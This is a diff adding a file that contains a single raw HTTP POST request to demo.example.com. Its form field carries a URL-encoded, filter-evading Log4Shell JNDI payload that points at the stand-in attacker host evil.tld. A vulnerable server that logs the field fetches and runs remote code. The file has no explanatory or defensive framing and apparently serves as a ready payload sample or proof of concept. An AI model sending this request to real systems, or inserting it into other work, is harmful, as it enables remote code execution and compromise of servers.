@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 84
+Connection: close
+
+redirect=%24%7Bjndi%3A%24%7Blower%3Al%7D%24%7Blower%3Ad%7Dap%3A%2F%2Fevil.tld%2Fa%7D
